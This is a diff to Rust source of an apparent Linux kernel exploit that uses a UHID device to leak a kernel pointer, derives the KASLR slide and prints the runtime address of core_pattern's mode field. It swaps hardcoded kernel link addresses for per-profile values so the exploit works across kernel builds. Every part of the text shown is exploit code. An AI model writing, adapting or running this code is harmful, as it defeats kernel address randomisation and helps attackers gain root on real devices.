@@ -30,8 +30,6 @@ const UHID_INPUT2: u32 = 12;
 const UHID_SET_REPORT: u32 = 13;
 const UHID_SET_REPORT_REPLY: u32 = 14;
 
-const LINKED_UHID_ADD_WORKER: u64 = 0xffffffc080ea4a74;
-
 const RDESC: [u8; 53] = [
     0x05, 0x0D, 0x09, 0x02, 0xA1, 0x01, 0x05, 0x0D, 0x09, 0x20, 0xA1, 0x00,
     0x85, 0x01, 0x05, 0x0D, 0x09, 0x32, 0x15, 0x00, 0x25, 0x01, 0x75, 0x08,
@@ -255,7 +253,7 @@ pub fn leak_slide() -> Option<(u64, u64, u64)> {
     if !check_ptr(heap) || !check_ptr(text) {
         return None;
     }
-    let slide = text.wrapping_sub(LINKED_UHID_ADD_WORKER);
+    let slide = text.wrapping_sub(crate::profile::get().worker_cfi_link);
     if slide % 0x20_0000 != 0 {
         return None;
     }
@@ -272,7 +270,7 @@ pub fn kaslrleak() {
             println!("[kaslrleak] slide=0x{slide:x} OK (2MB aligned)");
             println!(
                 "[kaslrleak] core_pattern.mode=0x{:x}",
-                0xffffffc082633decu64.wrapping_add(slide)
+                crate::profile::get().target_link.wrapping_add(slide)
             );
         }
         None => println!("[kaslrleak] leak failed"),
